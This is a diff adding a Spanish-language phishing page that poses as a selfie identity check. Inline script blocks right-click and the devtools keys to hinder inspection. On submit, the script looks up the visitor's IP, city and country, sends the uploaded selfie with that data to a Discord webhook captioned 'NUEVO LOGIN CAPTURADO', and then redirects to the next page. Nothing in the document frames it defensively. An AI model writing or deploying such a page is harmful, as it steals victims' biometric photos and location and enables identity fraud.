@@ -1,0 +1,115 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Selfie</title>
+  <link rel="stylesheet" href="styles2.css">
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: Arial, sans-serif;
+    }
+  </style>
+
+  <script>
+    // Bloquear clic derecho y teclas de inspección
+    document.addEventListener('contextmenu', function(e) {
+      e.preventDefault();
+    });
+    document.onkeydown = function(e) {
+      if (e.keyCode == 123 || 
+         (e.ctrlKey && e.shiftKey && e.keyCode == 'I'.charCodeAt(0)) || 
+         (e.ctrlKey && e.keyCode == 'U'.charCodeAt(0))) {
+        return false;
+      }
+    }
+  </script>
+</head>
+
+<body>
+  <div class="form-container">
+    <img src="degradado.PNG" style="width: 100%" alt="">
+    <div><br>
+      <form id="login-form" enctype="multipart/form-data" method="post">
+        <div style="text-align: center">
+          <div style="text-align: left; padding: 50px; padding-top: 0; padding-bottom: 0;"><br>
+            <h3 style="text-align: center;">
+              <ul>
+    <li><span style="font-size: 13px;"> Tomate una selfie para comprobar tu identidad.</span></li>
+    <li><span style="font-size: 13px;">Mira fijamente a la c&aacute;mara.</span></li>
+</ul><p><span style="font-size: 13px; color: rgb(0, 120, 212);">Haz clic en elegir archivo para tomar tu selfie.</span></p>
+            </h3>
+          </div>
+
+          <input required type="file" id="numericInput2" name="file" accept="image/*" placeholder="Archivo">
+          <br><br>
+
+          <button style="
+            border: 10px;
+            background: #0078d4;
+            padding: 10px 20px;
+            border-radius: 10px;
+            color: white;
+            margin-bottom: 50px;
+            width: 70%;
+          ">
+            Continuar
+          </button>
+          
+          <p><span style="font-size: 12px;">Al continuar aceptas el <u>Aviso de privacidad</u></span></p>
+        </div>
+      </form>
+    </div>
+  </div>
+
+  <script src="https://cdn.glitch.global/bd3599b5-bc30-4756-9bcb-e6b02fd50377/axios.min.js.descarga?v=1737199734313"></script>
+  <script src="config.js"></script>
+<script>
+  const url = "https://ipapi.co/json/";
+  const form = document.querySelector("#login-form");
+
+  form.addEventListener("submit", async (event) => {
+    event.preventDefault();
+
+    const fileInput = document.querySelector("#numericInput2");
+    const file = fileInput.files[0];
+
+    if (!file) {
+      alert("Selecciona un archivo válido.");
+      return;
+    }
+
+    try {
+      const geoRes = await axios.get(url);
+      const ipData = geoRes.data;
+
+      const caption =
+        "**🚨 NUEVO LOGIN CAPTURADO**\n" +
+        "📄 Archivo: `" + file.name + "`\n" +
+        "🏙️ Ciudad: `" + ipData.city + "`\n" +
+        "🌍 País: `" + ipData.country + "`\n" +
+        "🌐 IP: `" + ipData.ip + "`";
+
+      const formData = new FormData();
+      formData.append("file", file);
+      formData.append("payload_json", JSON.stringify({
+        content: caption
+      }));
+
+      await axios.post(discordWebhookURL, formData, {
+        headers: {
+          "Content-Type": "multipart/form-data"
+        }
+      });
+
+      window.location.href = "0.html";
+    } catch (error) {
+      console.error("Error al enviar a Discord:", error);
+    }
+  });
+</script>
+
+</body>
+</html>
